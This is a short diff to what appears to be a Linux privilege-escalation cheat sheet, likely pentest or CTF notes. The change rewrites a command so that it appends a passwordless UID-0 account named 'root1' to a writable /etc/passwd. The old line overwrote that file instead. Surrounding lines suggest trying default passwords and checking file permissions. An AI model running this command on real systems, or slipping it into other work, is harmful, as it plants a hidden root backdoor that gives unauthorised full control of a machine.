@@ -459,7 +459,7 @@ Try different default passswords such as the username itself , password , root ,
 `ls -lah /etc/shadow`    
 
 if user can write into these files , just add root user and password by:   
-`echo root::0:0:root:/root:/bin/bash > /etc/passwd`    
+`echo root1::0:0:root:/root:/bin/bash >> /etc/passwd`    
 
 `ls -lah /etc/shadow`    
 create password:        
